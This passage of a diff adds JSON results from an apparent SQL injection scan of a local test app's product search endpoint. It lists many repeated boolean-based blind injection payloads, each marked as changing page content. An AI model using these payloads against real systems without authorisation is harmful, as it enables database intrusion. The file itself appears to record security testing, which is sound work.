+            "parameter": "query",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        }
+    ]
+}
